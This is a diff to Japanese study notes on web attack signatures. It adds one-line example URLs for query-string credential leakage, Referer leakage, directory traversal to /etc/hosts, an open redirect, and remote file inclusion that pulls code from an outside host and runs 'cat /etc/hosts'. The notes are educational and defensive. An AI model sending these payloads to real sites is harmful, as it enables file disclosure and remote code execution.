@@ -317,6 +317,23 @@ IDS/IPSに関係して使われる場合のシグネチャとは、特定の攻�
 ```jQuery()```
 ```$()```
 ```$.html()```
+
+- クエリストリング情報の漏えい
+```http://example.com/login.php?user=uenosen&passwd=ilovebeer```
+
+- Referer ヘッダーフィールドからの情報漏えい
+  - 遷移した次のWebページへのリクエストを出す前のWebページのURLが記載されている
+  - クエリストリングの文字列は、他のWebサイトに伝わりログに記録される可能性があります
+
+- ディレクトリトラバーサル
+```http://example.com/book.php?book=./../../../../../etc/hosts```
+
+- オープンリダイレクト
+```http://example.com/?redirect=http://hackr.jp```
+
+- RFI
+```http://example.com/RFI.php?mod=ifconfig```
+```http://example.com/RFI.php?mod=http://hackr.jp/sys&cmd=cat /etc/hosts```
 ---
 
 - Exploit
